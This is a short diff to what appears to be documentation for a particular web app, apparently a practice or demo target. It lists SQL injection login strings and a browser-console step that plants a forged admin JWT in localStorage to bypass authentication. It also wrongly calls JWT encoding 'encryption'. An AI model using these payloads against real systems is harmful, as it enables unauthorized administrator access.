@@ -100,10 +100,10 @@ admin' --
 ' OR '1'='1
 ``` -->
 
-to hack authtentification execute in browser:
+to hack authtentification with jwt base64 encryption execute in browser console (for { username: 'admin', group: 'admin_group' }):
 
 ``` javascript
-localStorage.setItem('user', JSON.stringify({ username: 'admin', group: 'admin_group' }));
+localStorage.setItem('token','eyJhbGciOiJIUzI1NiJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwiZ3JvdXAiOiJhZG1pbl9ncm91cCJ9.iDlyFT1r1ov942aYRi5uoMAfW1EkSOwN7h_0sgpVKwk');
 window.location.reload();
 ```
 
